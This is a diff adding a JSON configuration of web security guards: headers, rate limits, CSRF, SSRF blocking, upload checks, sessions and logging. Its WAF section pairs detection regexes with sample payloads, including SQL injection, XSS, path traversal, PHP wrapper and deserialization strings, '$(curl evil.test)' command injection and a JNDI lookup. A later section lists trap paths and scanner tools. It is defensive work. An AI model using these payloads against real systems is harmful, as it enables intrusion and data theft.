@@ -1,0 +1,494 @@
+{
+  "sourceHash": "c9ea7db99cc1d0401f2bac5a0a942284dbec632f6d78d7d50b9426df85e3f26d",
+  "guards": {
+    "G01": {
+      "title": "보안 응답 헤더 (CSP nonce)",
+      "mode": "enforce",
+      "config": {
+        "headers": {
+          "Content-Security-Policy": "default-src 'self'; script-src 'nonce-{nonce}' 'strict-dynamic'; style-src 'self' 'nonce-{nonce}'; img-src 'self' data:; object-src 'none'; base-uri 'none'; form-action 'self'; frame-ancestors 'none'",
+          "Strict-Transport-Security": "max-age=31536000",
+          "X-Content-Type-Options": "nosniff",
+          "X-Frame-Options": "DENY",
+          "Referrer-Policy": "strict-origin-when-cross-origin",
+          "Permissions-Policy": "camera=(), microphone=(), geolocation=()",
+          "Cross-Origin-Opener-Policy": "same-origin",
+          "Cross-Origin-Resource-Policy": "same-origin"
+        }
+      }
+    },
+    "G02": {
+      "title": "요청 속도 제한",
+      "mode": "enforce",
+      "config": {
+        "default": {
+          "limit": 300,
+          "windowSec": 60
+        },
+        "rules": [
+          {
+            "name": "auth",
+            "prefixes": [
+              "/login",
+              "/login.php",
+              "/api/login",
+              "/signup",
+              "/password-reset"
+            ],
+            "limit": 10,
+            "windowSec": 60
+          }
+        ],
+        "account": {
+          "limit": 10,
+          "windowSec": 900
+        }
+      }
+    },
+    "G03": {
+      "title": "요청 형태 검증",
+      "mode": "enforce",
+      "config": {
+        "methods": [
+          "GET",
+          "HEAD",
+          "POST",
+          "PUT",
+          "PATCH",
+          "DELETE",
+          "OPTIONS"
+        ],
+        "contentTypes": [
+          "application/json",
+          "application/x-www-form-urlencoded",
+          "multipart/form-data"
+        ],
+        "maxUrlLength": 4096,
+        "maxBodyBytes": 1048576,
+        "maxMultipartBytes": 10485760,
+        "maxDepth": 12,
+        "maxFields": 1000,
+        "bannedKeys": [
+          "__proto__",
+          "constructor",
+          "prototype",
+          "$ne",
+          "$eq",
+          "$gt",
+          "$gte",
+          "$lt",
+          "$lte",
+          "$in",
+          "$nin",
+          "$or",
+          "$and",
+          "$not",
+          "$nor",
+          "$regex",
+          "$where",
+          "$expr",
+          "$function"
+        ]
+      }
+    },
+    "G04": {
+      "title": "CSRF 방어",
+      "mode": "enforce",
+      "config": {
+        "safeMethods": [
+          "GET",
+          "HEAD",
+          "OPTIONS"
+        ],
+        "header": "x-csrf-token",
+        "field": "_csrf",
+        "ttlSec": 7200
+      }
+    },
+    "G05": {
+      "title": "공격 시그니처 탐지 (경량 WAF)",
+      "mode": "monitor",
+      "config": {
+        "threshold": 5,
+        "exemptFields": [
+          "password",
+          "passwd",
+          "new_password",
+          "_csrf"
+        ],
+        "headers": [
+          "user-agent",
+          "referer"
+        ],
+        "rules": [
+          {
+            "id": "sqli-union",
+            "score": 5,
+            "pattern": "\\bunion(?: all| distinct)? ?\\(? ?select\\b",
+            "bad": [
+              "1 UNION/**/SELECT pw FROM users",
+              "1 /*!50000union*/ all select 1"
+            ],
+            "good": [
+              "student union elections"
+            ]
+          },
+          {
+            "id": "sqli-tautology",
+            "score": 5,
+            "pattern": "['\"\\)] ?(?:or|and|\\|\\|) ?\\(? ?['\"]?([a-z0-9_]{1,32})['\"]? ?(?:=|like) ?['\"]?\\1\\b|\\b(?:or|and) (\\d{1,10}) ?= ?\\2\\b",
+            "bad": [
+              "' OR '1'='1",
+              "1 or 1=1",
+              "%27%20or%201%3D1--"
+            ],
+            "good": [
+              "O'Brien and sons",
+              "a=1 or b=2"
+            ]
+          },
+          {
+            "id": "sqli-time",
+            "score": 5,
+            "pattern": "\\b(?:pg_)?sleep ?\\( ?\\d+ ?\\)|\\bbenchmark ?\\( ?\\d+ ?,|\\bwaitfor delay\\b",
+            "bad": [
+              "1 AND SLEEP(5)",
+              "'; WAITFOR DELAY '0:0:5'"
+            ],
+            "good": [
+              "sleep (8 hours) matters"
+            ]
+          },
+          {
+            "id": "sqli-stacked",
+            "score": 5,
+            "pattern": "; ?(?:(?:drop|alter|truncate) (?:table|database)|delete from|insert into)\\b",
+            "bad": [
+              "1; DROP TABLE users"
+            ],
+            "good": [
+              "drop the table; then sit"
+            ]
+          },
+          {
+            "id": "xss-script",
+            "score": 5,
+            "pattern": "< ?\\/?script\\b",
+            "bad": [
+              "<ScRiPt>alert(1)</script>",
+              "%253Cscript%253E",
+              "&#60;script&#62;"
+            ],
+            "good": [
+              "movie script < 10 pages"
+            ]
+          },
+          {
+            "id": "xss-handler",
+            "score": 5,
+            "pattern": "<[a-z][^>]{0,200}\\bon[a-z]{3,24} ?=",
+            "bad": [
+              "<img src=x onerror=alert(1)>",
+              "<svg/onload=alert(1)>"
+            ],
+            "good": [
+              "price < 5 online = yes"
+            ]
+          },
+          {
+            "id": "xss-uri",
+            "score": 3,
+            "pattern": "\\b(?:java|vb)script ?:|\\bdata:text\\/html\\b",
+            "bad": [
+              "javascript:alert(1)"
+            ],
+            "good": [
+              "learn javascript today"
+            ]
+          },
+          {
+            "id": "path-traversal",
+            "score": 5,
+            "pattern": "(?:\\.\\.[\\/\\\\]){2,}|\\/etc\\/(?:passwd|shadow)\\b|\\/proc\\/self\\/",
+            "bad": [
+              "..%2f..%2fconfig",
+              "/etc/passwd"
+            ],
+            "good": [
+              "wait... / okay",
+              "../readme"
+            ]
+          },
+          {
+            "id": "php-wrapper",
+            "score": 5,
+            "pattern": "\\b(?:php|phar|expect|zip|glob):\\/\\/",
+            "bad": [
+              "php://filter/convert.base64-encode/resource=index"
+            ],
+            "good": [
+              "https://php.net/manual"
+            ]
+          },
+          {
+            "id": "php-object",
+            "score": 5,
+            "pattern": "(?:^|[;{}])[oc]:\\+?\\d{1,6}:\"[a-z_\\\\]",
+            "bad": [
+              "O:8:\"Exploit_\":0:{}"
+            ],
+            "good": [
+              "ratio 2:3:\"x\""
+            ]
+          },
+          {
+            "id": "cmd-injection",
+            "score": 5,
+            "pattern": "(?:;|\\||&&|\\$\\(|\\x60) ?(?:cat|curl|wget|nc|bash|sh|whoami|powershell|python3?|perl)\\b",
+            "bad": [
+              "8.8.8.8; cat /tmp/x",
+              "$(curl evil.test)"
+            ],
+            "good": [
+              "my cat & dog"
+            ]
+          },
+          {
+            "id": "jndi",
+            "score": 5,
+            "pattern": "\\$\\{ ?(?:jndi|lower|upper):",
+            "bad": [
+              "${jndi:ldap://x/a}"
+            ],
+            "good": [
+              "${name}"
+            ]
+          },
+          {
+            "id": "ssti",
+            "score": 5,
+            "pattern": "\\{\\{.{0,100}(?:\\d ?\\* ?\\d|__class__|constructor).{0,100}\\}\\}",
+            "bad": [
+              "{{7*7}}"
+            ],
+            "good": [
+              "{{name}}"
+            ]
+          }
+        ]
+      }
+    },
+    "G06": {
+      "title": "출력 인코딩",
+      "mode": "enforce",
+      "config": {
+        "urlSchemes": [
+          "http",
+          "https",
+          "mailto"
+        ]
+      }
+    },
+    "G07": {
+      "title": "SQL 바인딩",
+      "mode": "enforce",
+      "config": {
+        "scalarOnly": true
+      }
+    },
+    "G08": {
+      "title": "파일 업로드 검증",
+      "mode": "enforce",
+      "config": {
+        "maxBytes": 10485760,
+        "types": {
+          "png": {
+            "mime": "image/png",
+            "magic": [
+              [
+                0,
+                "89504e470d0a1a0a"
+              ]
+            ]
+          },
+          "jpg": {
+            "mime": "image/jpeg",
+            "magic": [
+              [
+                0,
+                "ffd8ff"
+              ]
+            ]
+          },
+          "jpeg": {
+            "mime": "image/jpeg",
+            "magic": [
+              [
+                0,
+                "ffd8ff"
+              ]
+            ]
+          },
+          "gif": {
+            "mime": "image/gif",
+            "magic": [
+              [
+                0,
+                "47494638"
+              ]
+            ]
+          },
+          "webp": {
+            "mime": "image/webp",
+            "magic": [
+              [
+                0,
+                "52494646"
+              ],
+              [
+                8,
+                "57454250"
+              ]
+            ]
+          },
+          "pdf": {
+            "mime": "application/pdf",
+            "magic": [
+              [
+                0,
+                "255044462d"
+              ]
+            ]
+          }
+        }
+      }
+    },
+    "G09": {
+      "title": "파일 경로 격리",
+      "mode": "enforce",
+      "config": {
+        "maxLength": 1024
+      }
+    },
+    "G10": {
+      "title": "SSRF 방어",
+      "mode": "enforce",
+      "config": {
+        "schemes": [
+          "https"
+        ],
+        "ports": [
+          443
+        ],
+        "timeoutMs": 5000,
+        "maxResponseBytes": 5242880,
+        "blockedCidrs": [
+          "0.0.0.0/8",
+          "10.0.0.0/8",
+          "100.64.0.0/10",
+          "127.0.0.0/8",
+          "169.254.0.0/16",
+          "172.16.0.0/12",
+          "192.0.0.0/24",
+          "192.0.2.0/24",
+          "192.88.99.0/24",
+          "192.168.0.0/16",
+          "198.18.0.0/15",
+          "198.51.100.0/24",
+          "203.0.113.0/24",
+          "224.0.0.0/4",
+          "240.0.0.0/4",
+          "::/96",
+          "::ffff:0:0/96",
+          "64:ff9b::/96",
+          "64:ff9b:1::/48",
+          "100::/64",
+          "2001::/23",
+          "2001:db8::/32",
+          "2002::/16",
+          "fc00::/7",
+          "fe80::/10",
+          "ff00::/8"
+        ]
+      }
+    },
+    "G11": {
+      "title": "비밀번호·세션",
+      "mode": "enforce",
+      "config": {
+        "minLength": 12,
+        "maxLength": 128,
+        "scrypt": {
+          "ln": 17,
+          "r": 8,
+          "p": 1
+        },
+        "cookieName": "__Host-sid",
+        "idleSec": 1800,
+        "absoluteSec": 43200
+      }
+    },
+    "G12": {
+      "title": "감사 로그",
+      "mode": "enforce",
+      "config": {
+        "redactKeys": [
+          "password",
+          "passwd",
+          "token",
+          "secret",
+          "authorization",
+          "cookie",
+          "csrf"
+        ],
+        "maxValueLength": 512
+      }
+    },
+    "G13": {
+      "title": "공격 에이전트 식별·격리",
+      "mode": "enforce",
+      "config": {
+        "windowSec": 600,
+        "quarantineScore": 10,
+        "scores": {
+          "trap": 6,
+          "tool": 10,
+          "shape": 4,
+          "signature": 4
+        },
+        "traps": [
+          "/.env",
+          "/.git",
+          "/.svn",
+          "/.aws",
+          "/.ssh",
+          "/wp-login.php",
+          "/wp-admin",
+          "/xmlrpc.php",
+          "/phpmyadmin",
+          "/phpinfo.php",
+          "/cgi-bin",
+          "/actuator",
+          "/server-status",
+          "/vendor/phpunit"
+        ],
+        "tools": [
+          "sqlmap",
+          "nikto",
+          "nuclei",
+          "acunetix",
+          "nessus",
+          "masscan",
+          "zgrab",
+          "wpscan",
+          "dirbuster",
+          "gobuster",
+          "feroxbuster",
+          "ffuf",
+          "havij",
+          "commix"
+        ]
+      }
+    }
+  }
+}
